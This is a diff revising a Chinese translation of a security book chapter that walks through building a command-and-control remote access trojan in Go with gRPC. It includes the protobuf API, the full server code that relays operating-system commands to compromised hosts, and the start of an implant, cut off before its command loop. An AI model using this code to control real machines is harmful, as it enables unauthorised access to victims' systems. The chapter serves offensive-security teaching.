@@ -1,113 +1,113 @@
-# 第14章：构建命令和控制的RAT
+# 第14章：构建命令与控制 RAT
 
-在本章，结合前几章的课程来构建一个基本的命令和控制 (C2) 的 `remote access Trojan (RAT)`。RAT病毒是攻击者用来在受害机器上远程执行操作的工具，例如访问文件系统、执行代码和嗅探网络流量。
+## 摘要
 
-构建这个 RAT 需要构建三个独立的工具：一个客户端植入、一个服务端和一个管理组件。客户端植入是RAT病毒在一个被破坏的工作站上运行的部分。服务器与植入的客户端交互，很像Cobalt Strike的团队服务器——广泛使用的C2工具的服务器组件——向受影响的系统发送命令。与使用单一服务来促进服务器和管理功能的团队服务端不同，我们将创建一个单独的、独立的管理组件，用于实际发出命令。该服务端充当中间人，编排被破坏系统和与管理组件交互的攻击者之间的通信。
+在本章中，我们将结合前面几章的内容，构建一个基本的命令与控制（C2）远程访问木马（remote access Trojan，RAT）。RAT 是攻击者用来在受害机器上远程执行操作的工具，例如访问文件系统、执行代码和嗅探网络流量。
 
-设计 RAT 的方法有无数种。在本章中，我们重点介绍如何处理远程访问的客户端和服务端通信。出于这个原因，我们先展示如何构建简单粗暴的东西，然后让您去做显著的改进让您改进过的版本更健壮。在多数情况下，这些改进需要用到前面章节中的内容和代码示例。你将运用你的知识、创造力和解决问题的能力来提高你的执行能力。
+构建这个 RAT 需要构建三个独立的工具：客户端植入程序（implant）、服务端和 admin 组件。植入程序是 RAT 在被攻陷的工作站上运行的部分。服务端负责与植入程序交互，很像 Cobalt Strike 的团队服务器（team server，这个广泛使用的 C2 工具的服务端组件）向被攻陷的系统发送命令。团队服务器用同一个服务同时承担服务端和管理功能，与之不同，我们会创建一个单独、独立的 admin 组件，专门用来下发命令。服务端则充当中间人，协调被攻陷的系统与通过 admin 组件操作的攻击者之间的通信。
 
-
+设计 RAT 的方法有无数种。本章的重点是演示如何处理远程访问中客户端与服务端之间的通信。因此，我们先演示如何构建一个简单、粗糙的版本，再让你去做大幅改进，使你自己的版本更健壮。这些改进在很多情况下需要复用前面章节的内容和代码示例。你要运用自己的知识、创造力和解决问题的能力来完善这个实现。
 
 ## 开始
 
-首先，让我们回顾一下将要做的事情：创建一个服务端，它以操作系统命令的形式从管理组件接收工作(也将创建管理组件)。 创建一个植入，定期轮询服务端获取新命令，然后将命令输出发布回服务端。 然后服务端将该结果返回给管理客户机，以便操作者(您)可以看到输出。 
+首先回顾一下要做的事：我们将创建一个服务端，它从 admin 组件（同样由我们创建）接收操作系统命令形式的工作；再创建一个植入程序，它定期轮询服务端以获取新命令，然后把命令输出发布回服务端；服务端再把结果交还给 admin 客户端，这样操作者（也就是你）就能看到输出。
 
-首先安装工具，用于帮助我们处理这些网络交互，并检查这个项目的目录结构。
+我们先安装一个帮助处理这些网络交互的工具，并查看这个项目的目录结构。
 
-### 安装Protocol Buffers 用于定义 gRPC API
+### 安装 Protocol Buffers 以定义 gRPC API
 
-用 `gRPC` 构建所有的网络交互，`gRPC` 是有 Google 开发的一款高性能的远程过程调用 （RPC）框架。 RPC框架允许客户端通过标准和定义的协议与服务端通信，而无需知晓任何底层细节。 gRPC框架在HTTP/2上运行，以一种高效的二进制结构通信消息。
+我们将用 gRPC 构建所有网络交互。gRPC 是 Google 创建的高性能远程过程调用（RPC）框架。RPC 框架允许客户端通过标准的、已定义的协议与服务端通信，而无需了解任何底层细节。gRPC 框架运行在 HTTP/2 之上，以高效的二进制结构传输消息。
 
-非常像其他的RPC机制，如 REST 或 SOAP，数据需要被定义，以便能够容易地序列化和反序列化。 幸运的是，有一种机制可以定义数据和API函数，因此可以与gRPC一起使用。 这个机制就是Protocol Buffers（也缩写为Protobuf），将API的标准语法和复杂的数据定义包含在 `.proto`文件中。 现有工具可将定义文件编译为Go支持的接口存根和数据类型。实际上，该工具可以生成各种语言的输出，也就是可以使用 `.proto` 文件生成 C# 存根和类型。
+与 REST、SOAP 等其他 RPC 机制类似，我们的数据结构需要先定义好，才能方便地序列化和反序列化。幸运的是，有一种机制可以定义数据和 API 函数，让我们能把它们与 gRPC 一起使用。这种机制就是 Protocol Buffers（简称 Protobuf），它为 API 和复杂数据的定义提供了标准语法，定义写在 `.proto` 文件里。现有工具可以把这个定义文件编译成 Go 可用的接口存根和数据类型。实际上，这些工具可以生成多种语言的输出，也就是说，你可以用同一个 `.proto` 文件生成 C# 的存根和类型。
 
-首先在系统中安装Protobuf编译器。 安装过程超出了本书的范围，但您可以在官方的 Go Protobuf库 https://github.com/golang/protobuf/ 上的“Installation”部分找到详细完整的安装信息。 同时，使用下面的命令安装gRPC包：
+你要做的第一件事是在系统上安装 Protobuf 编译器。安装过程不在本书讨论范围内，不过你可以在官方 Go Protobuf 仓库 https://github.com/golang/protobuf/ 的“Installation”一节找到完整的安装说明。此外，顺便用下面的命令安装 gRPC 包：
 
-```sh
+```bash
 > go get -u google.golang.org/grpc
 ```
 
-### 创建工程工作台
+### 创建项目工作区
 
-接下来，创建工程工作台。 创建四个子目录来存放三个组件（植入、服务端和管理组件）和定义 gRPC API 的文件。 每个组件的目录中，创建单个Go文件（与所在目录同名），该文件属于自己的 `main` 包。 这样可以作为独立的组件单独地编译和运行，且在组件上运行 `go build` 命令时会生成和目录同名的二进制。 同时，在 `grpcapi` 目录中创建名为 `implant.proto` 的文件。 该文件保存 Protobuf 架构和 gRPC API 定义。 目录结构应该像下面一样：
+接下来创建项目工作区。我们会创建四个子目录：三个分别存放三个组件（植入程序、服务端和 admin 组件），另一个存放 gRPC API 的定义文件。在每个组件目录中，创建一个与所在目录同名的 Go 文件，它属于自己的 `main` 包。这样每个组件都可以作为独立的程序单独编译和运行，并且在对组件运行 `go build` 时，会生成与目录同名、含义清晰的二进制文件。我们还会在 `grpcapi` 目录中创建名为 `implant.proto` 的文件，用来保存 Protobuf 模式（schema）和 gRPC API 定义。目录结构应如下所示：
 
-```sh
+```bash
 $ tree
 .
 |-- client
-| |-- client.go
+|   |-- client.go
 |-- grpcapi
-| |-- implant.proto
+|   |-- implant.proto
 |-- implant
-| |-- implant.go
+|   |-- implant.go
 |-- server
-| |-- server.go
+    |-- server.go
 ```
 
-创建了结构之后，我们就可以开始构建我们的实现了。在接下来的几个小节中，将带您浏览每个文件的内容。
-
+创建好目录结构后，就可以开始构建实现了。在接下来的几节中，我们会逐个文件讲解其内容。
 
 ## 定义并构建 gRPC API
 
-下一个任务是定义gRPC API将使用的功能和数据。 与构建和使用 REST 端点不同，后者具有相当明确的一组期望（例如，它们使用 HTTP 动词和 URL 路径来定义对哪些数据采取哪些操作），gRPC 更随意。 可以有效地定义一个API服务，并将该服务的函数原型和数据类型与之绑定。 使用 Protobufs 定义API。 用Google搜索可以很快地找到Protobufs语法的完整说明，但是这里我们做个简短介绍。
+下一项工作是定义 gRPC API 将使用的功能和数据。构建和使用 REST 端点时，人们对它们有相当明确的预期（例如，使用 HTTP 动词和 URL 路径来定义对哪些数据执行什么操作），而 gRPC 则更随意。你实际上是定义一个 API 服务，并把该服务的函数原型和数据类型绑定到它上面。我们将使用 Protobuf 来定义 API。Protobuf 语法的完整说明用 Google 搜一下就能找到，这里只做简要介绍。
 
-至少，我们需要定义一个管理服务，操作者使用它向服务端发送操作系统命令(工作)。 同时也需要一个植入服务，用于从服务端获取工作，并将命令输出发送回服务端。 清单 14-1 是 `implant.proto` 文件的内容。 （所有的代码清单都在 github 仓库 https://github.com/blackhat-go/bhg/ 跟目录下。）
+我们至少需要定义两个服务：一个是 admin 服务，供操作者向服务端发送操作系统命令（工作）；另一个是 implant 服务，供植入程序从服务端获取工作，并把命令输出发送回服务端。清单 14-1 展示了 `implant.proto` 文件的内容。（所有以 / 开头的代码清单路径，都位于配套的 GitHub 仓库 https://github.com/blackhat-go/bhg/ 下。）
 
-```proto
+```protobuf
 //implant.proto
 syntax = "proto3";
-package grpcapi;
+package grpcapi; ❶
 
 // Implant defines our C2 API functions
-service Implant {
+service Implant { ❷
 	rpc FetchCommand (Empty) returns (Command);
 	rpc SendOutput (Command) returns (Empty);
 }
 
 // Admin defines our Admin API functions
-service Admin {
+service Admin { ❸
 	rpc RunCommand (Command) returns (Command);
 }
 
 // Command defines a with both input and output fields
-message Command {
+message Command { ❹
 	string In = 1;
 	string Out = 2;
 }
 
 // Empty defines an empty message used in place of null
-message Empty {
+message Empty { ❺
 }
 ```
 
-清单 14-1：用 Protobuf 定义 gRPC API (/ch-14/grpcapi/implant.proto)
+*清单 14-1：用 Protobuf 定义 gRPC API（[/ch-14/grpcapi/implant.proto](https://github.com/blackhat-go/bhg/blob/master/ch-14/grpcapi/implant.proto)）*
 
-还记得如何将这个定义的文件编译为Go特定的工件？ 好吧，明确地包含`package grpcapi` 来告诉编译器，我们希望在 `grpcapi` 包下创建这些工作。 包的名字是随意的。 这里使用是为了确保API代码与其他组件保持分离。
+还记得我们打算把这个定义文件编译成 Go 专用的产物吗？为此，我们显式写上 `package grpcapi` ❶，告诉编译器把这些产物生成在 `grpcapi` 包下。包名是任意的，我们选这个名字是为了让 API 代码与其他组件保持分离。
 
-然后定义了一个名为 `Implant` 的服务和一个名为 `Admin` 的服务。 将其分开是因为 `Implant` 组件以不同于 `Admin` 客户端的方式与API交互。 举例来说，我们不希望 `Implant` 向我们的服务发送操作系统命令，就像我们不希望我们的 `Admin` 组件将命令输出发送到服务端一样。 
+接着，我们的模式定义了名为 `Implant` 的服务和名为 `Admin` 的服务。把它们分开，是因为我们预期 `Implant` 组件与 API 的交互方式不同于 `Admin` 客户端。例如，我们不希望 `Implant` 向服务端发送操作系统命令类的工作，就像我们不希望 `Admin` 组件向服务端发送命令输出一样。
 
-在 `Implant` 服务中定义了两个方法：`FetchCommand 和 Send Output`。 定义这些方法就像在Go中定义 `interface` 一样。 也可以说任何 `Implant` 服务的实现都需要实现这两个方法。 `FetchCommand` 使用 `Empty` 消息作为参数，且返回 `Command` 消息，将从服务端检索任何未完成的操作系统命令。 `SendOutput` 将 `Command` 消息（包含命令输出）发送回服务端。 刚刚提到的这些消息是任意的、复杂的数据结构，其中包含我们在端点之间来回传递数据所必需的字段。
+我们在 `Implant` 服务上定义了两个方法：`FetchCommand` 和 `SendOutput` ❷。定义这些方法就像在 Go 中定义 `interface`：我们是在声明，`Implant` 服务的任何实现都必须实现这两个方法。`FetchCommand` 以一个 `Empty` 消息为参数，返回一个 `Command` 消息，用来从服务端取回所有尚未处理的操作系统命令。`SendOutput` 把一个 `Command` 消息（其中包含命令输出）发送回服务端。这些消息稍后会讲到，它们是任意的复杂数据结构，包含我们在端点之间来回传递数据所需的字段。
 
-`Admin` 服务定义了一个方法：`RunCommand` ，使用 `Command` 消息作为参数，并期望读回一个`Command` 消息。 其目的是让您，即 RAT 操作者，可以在具有运行植入程序的远程系统上运行操作系统命令。 
+`Admin` 服务只定义了一个方法 `RunCommand`，它以一个 `Command` 消息为参数，并期望读回一个 `Command` 消息 ❸。它的用途是让你（RAT 的操作者）能够在运行着植入程序的远程系统上执行操作系统命令。
 
-最后，定义了要传递的两个消息：`Command` 和 `Empty`。 `Command`有两个字段， 一个用于保存操作系统命令本身（名为 `In` 的字符串），另一用于保存命令输出（名为 `Out` 的字符串）。 注意，消息和字段的名字都是随意的，但是给每个字段都赋值了一个数字值。 您可能想知道，如果我们将`In` 和 `Out` 们定义为字符串，为何他们赋值数值。 答案是这只是模式定义，并非是实现。 这些数字表示消息中的字段在消息中的偏移。 也就是， `In` 先出现，`Out` 后出现。 `Empty` 中没有字段。 这是为了解决 Protobuf 不明确允许将空值传递到 RPC 方法或从 RPC 方法返回这一事实的技巧。 
+最后，我们定义要传递的两个消息：`Command` 和 `Empty`。`Command` 消息包含两个字段，一个用来保存操作系统命令本身（名为 `In` 的字符串），另一个用来保存命令输出（名为 `Out` 的字符串）❹。注意，消息名和字段名是任意的，但我们给每个字段都分配了一个数字。你可能会问，既然把 `In` 和 `Out` 定义成了字符串，为什么还要给它们分配数字？答案是，这里只是模式定义，而不是实现。这些数字表示字段在消息中出现的顺序位置：也就是说，`In` 先出现，`Out` 后出现。`Empty` 消息不包含任何字段 ❺。这是个变通的小技巧，因为 Protobuf 并不明确允许向 RPC 方法传入空值，或从 RPC 方法返回空值。
 
-现在有了模式。 需要编译该模式才算完成 gRPC的定义。 在 `grpcapi` 目录下执行下面的命令：
+现在我们有了模式。要完成 gRPC 的定义，还需要编译这个模式。在 `grpcapi` 目录下运行下面的命令：
 
-```sh
+```bash
 > protoc -I . implant.proto --go_out=plugins=grpc:./
 ```
 
-在前面提到的初始化安装完成后这个命令才能用，该命令的作用是在当前目录下搜索名问 `implant.proto` 的 Protobuf 文件， 并在当前目录下生成特定于Go的输出。 一旦成功执行，在 `grpcapi` 目录下应该会生成名为 `implant.pb.go` 的新文件。 这个新文件包含了在Protobuf模式中创建的服务和消息的 `interface` 和 `struct` 定义。 我们将使用这些来构建我们的服务，植入和管理组件。 让我们一个一个来构建。
+这个命令在你完成前面提到的初始安装之后即可使用。它会在当前目录中查找名为 `implant.proto` 的 Protobuf 文件，并在当前目录生成 Go 专用的输出。成功执行后，`grpcapi` 目录中会出现一个名为 `implant.pb.go` 的新文件，其中包含 Protobuf 模式里所创建的服务和消息对应的 `interface` 与 `struct` 定义。我们将借助它来构建服务端、植入程序和 admin 组件。下面逐个来构建。
 
 ## 创建服务端
 
-先从创建服务端开始，该服务端接收管理客户端的命令并从植入端轮询。 服务端是这几个组件中最复杂的，因为需要实现 `Implant` 和 `Admin` 服务。 另外， 还因为该服务端扮演管理组件和直入端之间的中间人，需要代理和管理进出双方的消息。 
+我们先从服务端开始，它接收来自 admin 客户端的命令，并接收来自植入程序的轮询。服务端是几个组件中最复杂的，因为它需要同时实现 `Implant` 和 `Admin` 两个服务。此外，由于它充当 admin 组件和植入程序之间的中间人，因此需要代理并管理双方来回传递的消息。
 
 ### 实现 Protocol 接口
 
-先来看下在 `server/server.go`（清单 14-2）中的服务端的内部结构。 在这里，实现了必要的接口方法，用于服务端从共享管道中读取和写入命令。 
+先来看看 `server/server.go` 中服务端的内部实现（清单 14-2）。这里我们实现了服务端所需的接口方法，使其能够从共享通道读取命令，并向共享通道写入命令。
+
 ```go
-type implantServer struct {
+type implantServer struct { ❶
 	work, output chan *grpcapi.Command
 }
 
@@ -115,7 +115,7 @@ type adminServer struct {
 	work, output chan *grpcapi.Command
 }
 
-func NewImplantServer(work, output chan *grpcapi.Command) *implantServer {
+func NewImplantServer(work, output chan *grpcapi.Command) *implantServer { ❷
 	s := new(implantServer)
 	s.work = work
 	s.output = output
@@ -129,26 +129,26 @@ func NewAdminServer(work, output chan *grpcapi.Command) *adminServer {
 	return s
 }
 
-func (s *implantServer) FetchCommand(ctx context.Context, empty *grpcapi.Empty) (*grpcapi.Command, error) {
+func (s *implantServer) FetchCommand(ctx context.Context, empty *grpcapi.Empty) (*grpcapi.Command, error) { ❸
 	var cmd = new(grpcapi.Command)
-	select {
+	select { ❹
 	case cmd, ok := <-s.work:
 		if ok {
 			return cmd, nil
 		}
 		return cmd, errors.New("channel closed")
 	default:
-	// No work
-	return cmd, nil
+		// No work
+		return cmd, nil
 	}
 }
 
-func (s *implantServer) SendOutput(ctx context.Context, result *grpcapi.Command) (*grpcapi.Empty, error) {
+func (s *implantServer) SendOutput(ctx context.Context, result *grpcapi.Command) (*grpcapi.Empty, error) { ❺
 	s.output <- result
 	return &grpcapi.Empty{}, nil
 }
 
-func (s *adminServer) RunCommand(ctx context.Context, cmd *grpcapi.Command) (*grpcapi.Command, error) {
+func (s *adminServer) RunCommand(ctx context.Context, cmd *grpcapi.Command) (*grpcapi.Command, error) { ❻
 	var res *grpcapi.Command
 	go func() {
 		s.work <- cmd
@@ -157,255 +157,248 @@ func (s *adminServer) RunCommand(ctx context.Context, cmd *grpcapi.Command) (*gr
 	return res, nil
 }
 ```
-清单 14-2：定义服务类型 (/ch-14/server/server.go)
 
-为提供管理和植入的API，需要定义实现所有必要接口方法的服务类型。 这是启动 `Implant` 或 `Admin` 的唯一方式。 就是说，需要正确地定义 `Fetch Command(ctx context.Context, empty *grpcapi.Empty)`、 `SendOutput(ctx context.Context, result *grpcapi.Command)`、 和 `RunCommand(ctx context.Context, cmd *grpcapi.Command)` 方法 。 为了让植入端和管理API互斥，将它们以独立的类型来实现。 
+*清单 14-2：定义服务端类型（[/ch-14/server/server.go](https://github.com/blackhat-go/bhg/blob/master/ch-14/server/server.go)）*
 
-首先创建名为 `implantServer` 和 `adminServer` 的结构体，他们都将实现必要的方法。 每个类型含有相同的字段：两个管道，用于收发工作和命令输出。 这是我们的服务器在管理和植入组件之间代理命令及其响应的一种非常简单的方法。
+要提供 admin 和 implant 两套 API，我们需要定义服务端类型，并实现所有必需的接口方法。这是启动 `Implant` 或 `Admin` 服务的唯一方式。也就是说，我们必须正确定义 `FetchCommand(ctx context.Context, empty *grpcapi.Empty)`、`SendOutput(ctx context.Context, result *grpcapi.Command)` 和 `RunCommand(ctx context.Context, cmd *grpcapi.Command)` 这几个方法。为了让植入程序 API 和 admin API 互不干扰，我们把它们实现为各自独立的类型。
 
-接下来定义了一对辅助函数，`NewImplantServer(work, output chan *grpcapi.Command) 和 NewAdminServer(work, output chan *grpcapi .Command)` ，用于创建 `implantServer` 和 `adminServer` 的新实例。 它们的存在只是为了确保管道能被正确地初始化。 
+首先，我们创建名为 `implantServer` 和 `adminServer` 的结构体，由它们来实现所需的方法 ❶。两个类型包含相同的字段：两个通道，分别用于收发工作和命令输出。这是让服务端在 admin 组件和植入程序之间代理命令及其响应的一种相当简单的办法。
 
-接下来是有趣的部分：gRPC方法的实现。 您可能注意到这些方法没有和 Protobuf 模式中的完全匹配。 例如，每个方法接收 `context.Context` 类型的参数且返回一个 `error`。 之前运行的 `protoc` 命令来编译 Protobuf 时，将这些添加到生成文件中的每个接口方法的定义中。 这让我们管理请求上下文和返回错误。 对于大多数网络通信这是非常标准的东西。 编译器使我们不必在我们的Protobuf文件中明确要求这样做。 
+接下来，我们定义一对辅助函数 `NewImplantServer(work, output chan *grpcapi.Command)` 和 `NewAdminServer(work, output chan *grpcapi.Command)`，用来创建新的 `implantServer` 和 `adminServer` 实例 ❷。它们的存在只是为了确保通道被正确初始化。
 
-实现的第一个方法是 `implantServer, FetchCommand(ctx context.Context, empty *grpcapi.Empty)`，接收一个 `*grpcapi.Empty` 并返回一个 `*grpcapi.Command` 。 回想下定义 `Empty` 类型是因为gRPC不允许显示地使用空值。 我们不需接收任何输入，因为客户端植入会调用 `FetchCommand(ctx context.Context, empty *grpcapi.Empty)` 方法作为一种轮询机制，询问“嘿，您有工作给我吗？” 这个方法的逻辑有点复杂，因为仅当有真正的任务需要发送时才发送给值入端。 因此，在 `work` 管道上使用了 `select` 语句来确定是否有任务要做。 用这种方式从管道中读取是 `nonblocking`，意思是如果从管道中没有读取到数据就会执行 `default` 情况。 这是理想的，因为我们将让植入端定期调用 `FetchCommand(ctx context.Context, empty *grpcapi.Empty)` 作为一种近乎实时的工作方式。如果在通道中有任务，则返回该命令。在幕后，命令将被序列化并通过网络发送回植入端。
+接下来是有意思的部分：gRPC 方法的实现。你可能注意到，这些方法与 Protobuf 模式并不完全一致。例如，每个方法都接收一个 `context.Context` 参数，并返回一个 `error`。这是你之前运行的 `protoc` 命令在编译模式时，加到生成文件里每个接口方法定义上的。这让我们可以管理请求上下文并返回错误，这对大多数网络通信来说都是很标准的做法。编译器让我们不必在模式文件中显式地写出这些要求。
 
-`implantServer` 的第二个方法是 `SendOutput(ctx context.Context, result *grpcapi.Command)` ，将接收到的 `*grpcapi.Command` 放入到 `output` 管道。 回想一下，我们定义的 `Command`  不仅有一个用于运行命令的字符串字段，还有一个用于保存命令输出的字段。 因为我们接收到的 `Command` 的输出字段填充了命令的结果（由植入端运行），因此，`SendOutput(ctx context.Context, result *grpcapi.Command)` 方法简单地从植入端取的结果，并将其放到管理组件稍后读取的管道中。
+我们在 `implantServer` 上实现的第一个方法是 `FetchCommand(ctx context.Context, empty *grpcapi.Empty)`，它接收一个 `*grpcapi.Empty`，返回一个 `*grpcapi.Command` ❸。回想一下，我们之所以定义 `Empty` 类型，是因为 gRPC 不允许显式使用空值。我们不需要接收任何输入，因为客户端植入程序会把调用 `FetchCommand(ctx context.Context, empty *grpcapi.Empty)` 当作一种轮询机制，问的是：“嘿，你有工作给我吗？”这个方法的逻辑稍微复杂一点，因为只有真正有工作可发时，我们才能把工作发给植入程序。所以，我们对 `work` 通道使用 `select` 语句 ❹ 来判断是否有工作。以这种方式读取通道是非阻塞的，也就是说，如果通道里没有可读的内容，就会执行 `default` 分支。这正合我们的需要，因为植入程序会定期调用 `FetchCommand(ctx context.Context, empty *grpcapi.Empty)`，以近乎实时的节奏获取工作。如果通道中有工作，我们就返回该命令。在幕后，这个命令会被序列化，并通过网络发回植入程序。
 
-最后一个是 `implantServer` 中的 `RunCommand(ctx context.Context, cmd *grpcapi .Command)`方法，被定义为 `adminServer` 类型。 接收还未发送到植入端的 `Command`。 表示管理组件想要值入端执行的一个任务单元。 使用一个 goroutine 将任务放置到 `work` 管道中。 因为这里使用的是一个没有缓存的管道，会阻塞执行。 不过我们需要能够从输出管道读取到数据，因此，使用 goroutine 将任务放到管道中并继续执行。 阻塞执行，等待 `output` 管道响应。 本质上让流程同步执行：发送一个命令到植入端，然后等待响应。 当收到响应后，返回结果。 同样，希望 `Command` 的结果，输出字段由植入端执行操作系统命令的结果填充。 
+`implantServer` 的第二个方法是 `SendOutput(ctx context.Context, result *grpcapi.Command)`，它把收到的 `*grpcapi.Command` 推入 `output` 通道 ❺。回想一下，我们定义的 `Command` 不仅有一个保存待执行命令的字符串字段，还有一个保存命令输出的字段。我们收到的 `Command` 的输出字段里已经填入了命令（由植入程序运行）的结果，因此 `SendOutput(ctx context.Context, result *grpcapi.Command)` 方法只需从植入程序取得这个结果，放入 admin 组件稍后会读取的通道即可。
 
-### `main()` 函数
+`implantServer` 的最后一个方法是 `RunCommand(ctx context.Context, cmd *grpcapi.Command)`（译注：原文如此；按清单 14-2 的代码，它实际定义在 `adminServer` 类型上）。它接收一个尚未发送给植入程序的 `Command` ❻，这个 `Command` 代表 admin 组件希望植入程序执行的一个工作单元。我们用一个 goroutine 把这个工作放入 `work` 通道。由于使用的是无缓冲通道，这个操作会阻塞执行；而我们又需要能从 `output` 通道读取，所以用 goroutine 把工作放进通道，让执行继续往下走。随后执行会阻塞，等待 `output` 通道上的响应。我们实际上把这个流程变成了一组同步的步骤：向植入程序发送命令，然后等待响应；收到响应后，返回结果。同样，我们期望这个结果（一个 `Command`）的输出字段里，已经填入了植入程序执行操作系统命令的结果。
 
-清单14-3是`server/server.go` 文件中的`main()` 函数，运行两个独立的服务——一个从管理端接收命令，另一个从值入端接收轮询。 使用两个监听者，以便能限制访问管理API——我们不希望任何人都与之交互——我们希望植入端监听一个可以从限制性网络访问的端口。 
+### 编写 `main()` 函数
+
+清单 14-3 展示了 `server/server.go` 文件中的 `main()` 函数，它运行两个独立的服务：一个接收来自 admin 客户端的命令，另一个接收来自植入程序的轮询。使用两个监听器，是为了能限制对 admin API 的访问（我们不希望任何人都能与它交互），同时让植入程序监听一个可以从限制严格的网络中访问的端口。
 
 ```go
 func main() {
-	var (
+	var ( ❶
 		implantListener, adminListener net.Listener
-		err error
-		opts []grpc.ServerOption
-		work, output chan *grpcapi.Command
+		err                            error
+		opts                           []grpc.ServerOption
+		work, output                   chan *grpcapi.Command
 	)
-	work, output = make(chan *grpcapi.Command), make(chan *grpcapi.Command)
-	implant := NewImplantServer(work, output)
+	work, output = make(chan *grpcapi.Command), make(chan *grpcapi.Command) ❷
+	implant := NewImplantServer(work, output) ❸
 	admin := NewAdminServer(work, output)
-	if implantListener, err = net.Listen("tcp", fmt.Sprintf("localhost:%d", 4444)); err != nil {
+	if implantListener, err = net.Listen("tcp", fmt.Sprintf("localhost:%d", 4444)); err != nil { ❹
 		log.Fatal(err)
 	}
 	if adminListener, err = net.Listen("tcp", fmt.Sprintf("localhost:%d", 9090)); err != nil {
 		log.Fatal(err)
 	}
-	grpcAdminServer, grpcImplantServer := grpc.NewServer(opts...), grpc.NewServer(opts...)
-	grpcapi.RegisterImplantServer(grpcImplantServer, implant)
+	grpcAdminServer, grpcImplantServer := grpc.NewServer(opts...), grpc.NewServer(opts...) ❺
+	grpcapi.RegisterImplantServer(grpcImplantServer, implant) ❻
 	grpcapi.RegisterAdminServer(grpcAdminServer, admin)
-	go func() {
+	go func() { ❼
 		grpcImplantServer.Serve(implantListener)
 	}()
-	grpcAdminServer.Serve(adminListener)
+	grpcAdminServer.Serve(adminListener) ❽
 }
 ```
-清单 14-3：运行管理和植入服务 (/ch-14/server/server.go)
 
-首先声明变量。 使用两个监听者：一个用于植入服务，另一个用于管理服务。 这样做是为了可以在与植入API分开的端口上提供管理API。
+*清单 14-3：运行 admin 和 implant 服务（[/ch-14/server/server.go](https://github.com/blackhat-go/bhg/blob/master/ch-14/server/server.go)）*
 
-创建用于在植入和管理服务间传递数据的管道。 需要注意的是，通过调用 `NewImplantServer (work, output) 和 NewAdminServer(work, output)` 使用相同的管道来初始化植入和管理服务。 通过使用一样的管道实例，可以让管理和植入服务再共享管道上回话。 
+首先，我们声明变量 ❶。我们使用两个监听器：一个用于植入程序服务，一个用于 admin 服务。这样做是为了能在与植入程序 API 不同的端口上提供 admin API。
 
-接下来，为每个服务初始化网络监听者，`implantListener` 绑定4444端口，`adminListener` 绑定9090端口。 一般使用80或443端口，这通常是HTTP/s 的网络出口，但在本例中，我们选择任意的端口仅用于测试，以及干扰开发机上运行的其他服务。 
+接着，我们创建用于在植入程序服务和 admin 服务之间传递消息的通道 ❷。注意，我们通过调用 `NewImplantServer(work, output)` 和 `NewAdminServer(work, output)` ❸，用同一组通道来初始化植入程序服务和 admin 服务。使用同一组通道实例，就能让 admin 服务和植入程序服务通过这些共享通道相互通信。
 
-我们已经定义了网络级监听器。 现在就设置gRPC服务和API。 通过调用 `grpc.NewServer()` 创建两个gRPC服务实例（一个用于管理API，一个用于植入API）。 这初始化核心gRPC服务器，它将为我们处理所有的网络通信等。 我们只需要告诉它使用我们的 API。 通过调用 `grpcapi.RegisterImplantServer(grpcImplantServer,implant)` 和 `grpcapi.RegisterAdminServer(grpcAdminServer, admin)` 来注册 API 实现的实例（在示例中名为 `implant` 和 `admin`）。 注意，尽管我们创建了名为 `grpcapi` 的包，但从未定义这两个函数；是 `protoc` 命令定义的。 这些函数在 `implant.pb.go` 中创建的，作为创建我们的植入和管理gRPC API 服务的新实例的一种手段。
-很狡猾！
+然后，我们为每个服务初始化网络监听器，把 `implantListener` 绑定到 4444 端口，把 `adminListener` 绑定到 9090 端口 ❹。通常我们会使用 80 或 443 端口，这两个 HTTP/HTTPS 端口一般都允许出站穿过网络，但在这个例子中，我们只是出于测试目的随便选了端口，同时也避免干扰开发机上运行的其他服务。
 
-至此，我们已经定义了 API 的实现并将它们注册为 gRPC 服务。 要做的最后一件事是，调用 `grpcImplantServer.Serve(implantListener)` 来启动植入服务。 在 goroutine 中执行此操作以防止代码阻塞。 毕竟，我们也要通过调用 `grpcAdminServer.Serve (adminListener)` 启动管理服务。
+网络层的监听器定义好了，接下来设置 gRPC 服务和 API。我们调用 `grpc.NewServer()` 创建两个 gRPC 服务实例（一个用于 admin API，一个用于植入程序 API）❺。这会初始化核心的 gRPC 服务器，由它替我们处理所有网络通信等事务，我们只需要告诉它使用我们的 API。具体做法是调用 `grpcapi.RegisterImplantServer(grpcImplantServer, implant)` ❻ 和 `grpcapi.RegisterAdminServer(grpcAdminServer, admin)`，注册 API 实现的实例（在我们的例子中名为 `implant` 和 `admin`）。注意，虽然我们创建了名为 `grpcapi` 的包，但从未定义过这两个函数，它们是由 `protoc` 命令定义的。`protoc` 在 `implant.pb.go` 中创建了这些函数，用来创建植入程序和 admin 两个 gRPC API 服务的新实例。相当巧妙！
 
-现在服务端完成了，可以通过运行 `go run server/server.go` 来启动。 当然，还有东西和服务交互，因此也不会有任何响应。 让我们进入下一部分——植入端。
+至此，我们已经定义了 API 的实现，并把它们注册成了 gRPC 服务。最后要做的是调用 `grpcImplantServer.Serve(implantListener)` 来启动植入程序服务 ❼。我们在 goroutine 中执行它，以避免代码被阻塞。毕竟，我们还要启动 admin 服务，也就是调用 `grpcAdminServer.Serve(adminListener)` ❽。
 
+服务端到此就完成了，你可以通过 `go run server/server.go` 启动它。当然，现在没有任何东西与服务端交互，所以什么也不会发生。我们继续看下一个组件：植入程序。
 
-## 创建客户端植入
+## 创建客户端植入程序
 
-客户端植入被设计来运行在被破坏的系统上。 作为我们运行操作系统命令的后门。 这本例中，植入端定期轮询服务，请求工作。如果没有工作要做，什么也不会发生。否则，植入端执行操作系统命令并将输出返回给服务器。 
+客户端植入程序被设计为在被攻陷的系统上运行。它充当后门，让我们可以通过它运行操作系统命令。在这个例子中，植入程序会定期轮询服务端，请求工作。如果没有工作，什么也不会发生；否则，植入程序会执行操作系统命令，并把输出发送回服务端。
 
-清单14-4是 `implant/implant.go` 的内容。 
+清单 14-4 展示了 `implant/implant.go` 的内容。
 
 ```go
 func main() {
-	var
-	(
-		opts []grpc.DialOption
-		conn *grpc.ClientConn
-		err error
-		client grpcapi.ImplantClient
+	var (
+		opts   []grpc.DialOption
+		conn   *grpc.ClientConn
+		err    error
+		client grpcapi.ImplantClient ❶
 	)
 
 	opts = append(opts, grpc.WithInsecure())
-	if conn, err = grpc.Dial(fmt.Sprintf("localhost:%d", 4444), opts...); err != nil { v
+	if conn, err = grpc.Dial(fmt.Sprintf("localhost:%d", 4444), opts...); err != nil { ❷
 		log.Fatal(err)
 	}
 	defer conn.Close()
-	client = grpcapi.NewImplantClient(conn) 
+	client = grpcapi.NewImplantClient(conn) ❸
 
 	ctx := context.Background()
-	for { 
